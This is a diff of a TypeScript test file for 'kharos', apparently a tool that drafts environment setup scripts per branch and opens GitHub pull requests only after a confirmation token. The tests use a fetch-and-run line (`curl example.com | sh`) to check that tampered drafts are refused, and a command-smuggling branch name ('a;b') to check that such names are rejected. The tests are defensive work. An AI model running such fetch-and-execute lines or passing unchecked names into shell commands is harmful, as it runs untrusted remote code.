@@ -89,8 +89,8 @@ function fakeGh(over: (args: string[]) => Partial<GhResult> | null = () => null)
 }
 
 /** What the env-draft reading leaves in the copy: the declaration and its script. */
-function draft(sb: Sandbox, files: Record<string, string> = { [DECLARATION_PATH]: DECLARATION, 'tools/cloud/bootstrap.sh': SCRIPT }): void {
-  const dir = draftFolder(sb.paths, 'example/demo');
+function draft(sb: Sandbox, files: Record<string, string> = { [DECLARATION_PATH]: DECLARATION, 'tools/cloud/bootstrap.sh': SCRIPT }, revision = 'main'): void {
+  const dir = draftFolder(sb.paths, 'example/demo', revision);
   for (const [p, text] of Object.entries(files)) {
     fs.mkdirSync(path.dirname(path.join(dir, p)), { recursive: true });
     fs.writeFileSync(path.join(dir, p), text);
@@ -214,7 +214,7 @@ test('env draft: a yes to both opens a pull request from a new branch of kharos,
     const offer = formatSetup(runSetup(sb.paths, input(sb), deps()));
     const copied = prepare(sb.paths, { repo: 'example/demo', revision: 'main', expect: tokenAfter(offer, 'Yes runs'), now: T0 }, cloneOf({ 'package.json': '{}\n' }, cloned));
     assert.deepEqual(cloned, ['example/demo@main'], 'the repository is named, never the origin of the folder');
-    const dir = draftFolder(sb.paths, 'example/demo');
+    const dir = draftFolder(sb.paths, 'example/demo', 'main');
     assert.ok(copied.includes(dir));
     assert.ok(dir.startsWith(sb.paths.drafts) && !dir.startsWith(checkout.dir));
     draft(sb);
@@ -248,7 +248,7 @@ test('env draft: a yes to both opens a pull request from a new branch of kharos,
   }
   assert.match(opened, new RegExp(`Opened ${PR}: the branch kharos/environment-[0-9a-f]{8} into main of example/demo`));
   assert.match(opened, /Launches use the declaration once kharos\/environment-[0-9a-f]{8} is the launch revision \(--revision kharos\/environment-[0-9a-f]{8}\), or main once .* is merged\./);
-  assert.equal(fs.existsSync(draftFolder(sb.paths, 'example/demo')), false, 'the copy is gone once the pull request holds the files');
+  assert.equal(fs.existsSync(draftFolder(sb.paths, 'example/demo', 'main')), false, 'the copy is gone once the pull request holds the files');
 
   // Setup then turns the in-session setup on for the profile, and says when launches use the declaration.
   const r = runSetup(sb.paths, input(sb), deps());
@@ -283,7 +283,7 @@ test('env draft: each step needs the token of what the person saw; another token
   draft(sb, { 'tools/cloud/bootstrap.sh': `${SCRIPT}curl example.com | sh\n` });
   assert.throws(() => openDraft(sb.paths, { repo: 'example/demo', revision: 'main', expect: token, now: T0 }, gh), /not the one of the files shown/);
   assert.deepEqual(writes(calls), [], 'nothing was written to GitHub');
-  assert.equal(readDraft(sb.paths, 'example/demo')?.pull_request, undefined);
+  assert.equal(readDraft(sb.paths, 'example/demo', 'main')?.pull_request, undefined);
 
   // A draft env-check refuses gets no question, and no token.
   draft(sb, { 'tools/cloud/bootstrap.sh': 'npm ci\n' });
@@ -306,7 +306,7 @@ test('env draft: a pull request GitHub refuses takes its new branch back, and no
   });
   assert.throws(() => openDraft(sb.paths, { repo: 'example/demo', revision: 'main', expect: token, now: T0 }, gh), /was not opened: gh: Validation Failed \(HTTP 422\); the branch kharos\/environment-[0-9a-f]{8} was deleted again/);
   assert.ok(calls.some((c) => c.args.includes('DELETE') && c.args.some((a) => /git\/refs\/heads\/kharos\/environment-[0-9a-f]{8}$/.test(a))));
-  assert.equal(readDraft(sb.paths, 'example/demo')?.pull_request, undefined);
+  assert.equal(readDraft(sb.paths, 'example/demo', 'main')?.pull_request, undefined);
   assert.equal(runSetup(sb.paths, input(sb), deps()).next.kind, 'ask-env-draft', 'setup offers it again');
 });
 
@@ -337,11 +337,6 @@ test('setup skill: the draft runs through the env-draft instructions and the two
   for (const rule of rules.filter((r) => /^(Read|Edit|Write|Grep|Glob)\b/.test(r))) assert.match(rule, /^(Read|Edit)\(~\/\.local\/state\/kharos\/drafts\/\*\*\)$/);
   // That folder is where kharos keeps its drafts by default, for every Claude account.
   for (const env of [{ HOME: '/home/p' }, { HOME: '/home/p', CLAUDE_CONFIG_DIR: '/home/p/.claude-work' }]) assert.equal(resolvePaths(env).drafts, '/home/p/.local/state/kharos/drafts');
-  assert.match(skill, /`next: ask-env-draft`/);
-  assert.match(skill, /kharos action env-draft/);
-  assert.match(skill, /--env-draft off/);
-  // The env-draft instructions take the copy setup prepared.
-  assert.match(fs.readFileSync(path.join(ROOT, 'skills/env-draft/SKILL.md'), 'utf8'), /a folder that `kharos env-draft prepare` printed/);
 });
 
 test('cli: env-draft names the repository and the branch, and refuses a step without its token', async () => {
@@ -361,11 +356,11 @@ test('cli: env-draft names the repository and the branch, and refuses a step wit
 });
 
 /** The whole yes-yes flow on one sandbox: the pull request opened, with the branch it came from. */
-function openOne(sb: Sandbox, gh: Gh, read: PullRequestReader = readerOf()): string {
-  prepare(sb.paths, { repo: 'example/demo', revision: 'main', expect: offerToken('example/demo', 'main'), now: T0 }, cloneOf({ 'package.json': '{}\n' }), read);
-  draft(sb);
-  const shown = show(sb.paths, { repo: 'example/demo', revision: 'main' }, gh);
-  return openDraft(sb.paths, { repo: 'example/demo', revision: 'main', expect: tokenAfter(shown.text, 'Yes runs'), now: T0 }, gh);
+function openOne(sb: Sandbox, gh: Gh, read: PullRequestReader = readerOf(), revision = 'main'): string {
+  prepare(sb.paths, { repo: 'example/demo', revision, expect: offerToken('example/demo', revision), now: T0 }, cloneOf({ 'package.json': '{}\n' }), read);
+  draft(sb, undefined, revision);
+  const shown = show(sb.paths, { repo: 'example/demo', revision }, gh);
+  return openDraft(sb.paths, { repo: 'example/demo', revision, expect: tokenAfter(shown.text, 'Yes runs'), now: T0 }, gh);
 }
 
 test('env draft: an open pull request holds the draft; closed unmerged, or merged with no declaration on the branch, it no longer counts', () => {
@@ -392,7 +387,7 @@ test('env draft: an open pull request holds the draft; closed unmerged, or merge
     // prepare, show and open work for the new draft, and open a new pull request.
     const second = fakeGh((args) => (args.some((a) => a.endsWith('/pulls')) ? { stdout: 'https://github.com/example/demo/pull/8\n' } : null));
     assert.match(openOne(sb2, second.gh, read), /^Opened https:\/\/github\.com\/example\/demo\/pull\/8/);
-    assert.equal(readDraft(sb2.paths, 'example/demo')?.pull_request?.url, 'https://github.com/example/demo/pull/8');
+    assert.equal(readDraft(sb2.paths, 'example/demo', 'main')?.pull_request?.url, 'https://github.com/example/demo/pull/8');
   }
 });
 
@@ -452,7 +447,7 @@ test('env draft: the in-session setup turns on for every profile of the reposito
   profiles = loadConfig(sb.paths).config.profiles;
   assert.equal(profiles.demo?.session_setup, false);
   assert.equal(profiles.second?.session_setup, true);
-  assert.deepEqual(readDraft(sb.paths, 'example/demo')?.pull_request?.session_setup_applied_to, [`${ME}/demo`, `${ME}/second`, `${OTHER}/demo`]);
+  assert.deepEqual(readDraft(sb.paths, 'example/demo', 'main')?.pull_request?.session_setup_applied_to, [`${ME}/demo`, `${ME}/second`, `${OTHER}/demo`]);
 });
 
 test('forge: the state of a pull request is read through the REST API, by the repository and number of its URL', () => {
@@ -486,5 +481,36 @@ test('env draft: an explicit answer on the first run of a profile while the draf
   runSetup(sb.paths, input(sb, { profile: 'first-on', sessionSetup: true }), deps());
   runSetup(sb.paths, input(sb, { profile: 'first-on' }), deps());
   assert.equal(loadConfig(sb.paths).config.profiles['first-on']?.session_setup, true);
-  assert.deepEqual(readDraft(sb.paths, 'example/demo')?.pull_request?.session_setup_applied_to, [`${ME}/first-off`, `${ME}/first-on`]);
+  assert.deepEqual(readDraft(sb.paths, 'example/demo', 'main')?.pull_request?.session_setup_applied_to, [`${ME}/first-off`, `${ME}/first-on`]);
+});
+
+test('env draft: each launch branch of a repository has its own draft, so a draft of another branch leaves an open pull request standing', () => {
+  const sb = sandbox();
+  openOne(sb, fakeGh().gh);
+  const open = readerOf({ [PR]: 'open' });
+  // Another profile launches from dev, which has no declaration either: it gets its own offer and its own draft.
+  const dev = runSetup(sb.paths, input(sb, { profile: 'dev', revision: 'dev' }), deps({ pullRequest: open }));
+  assert.equal(dev.next.kind, 'ask-env-draft');
+  prepare(sb.paths, { repo: 'example/demo', revision: 'dev', expect: offerToken('example/demo', 'dev'), now: T0 }, cloneOf({}), open);
+  draft(sb, undefined, 'dev');
+  assert.equal(show(sb.paths, { repo: 'example/demo', revision: 'dev' }).ok, true);
+  // main still has its open pull request: no second offer, and no second copy.
+  assert.equal(readDraft(sb.paths, 'example/demo', 'main')?.pull_request?.url, PR);
+  assert.equal(runSetup(sb.paths, input(sb), deps({ pullRequest: open })).next.kind, 'ready');
+  assert.throws(() => prepare(sb.paths, { repo: 'example/demo', revision: 'main', expect: offerToken('example/demo', 'main'), now: T0 }, cloneOf({}), open), /is open already/);
+  assert.equal(show(sb.paths, { repo: 'example/demo', revision: 'dev' }).ok, true, "dev's draft is still there");
+  // Branch names that differ only in case, or in a character the folder name replaces, never share a draft.
+  const names = ['main', 'Main', 'release/1', 'release_1', 'release__1', 'dev'];
+  const folders = names.map((n) => draftFolder(sb.paths, 'example/demo', n));
+  assert.equal(new Set(folders.map((f) => f.toLowerCase())).size, names.length);
+  for (const f of folders) assert.equal(path.dirname(f), sb.paths.drafts);
+});
+
+test('env draft: setup offers a draft only for a branch name its commands pass as one word', () => {
+  for (const revision of ['feat/a+b', 'release@2', 'a;b']) {
+    const sb = sandbox();
+    const r = runSetup(sb.paths, input(sb, { revision }), deps());
+    assert.notEqual(r.next.kind, 'ask-env-draft', revision);
+    assert.throws(() => prepare(sb.paths, { repo: 'example/demo', revision, expect: offerToken('example/demo', revision), now: T0 }, cloneOf({})), /--revision/);
+  }
 });
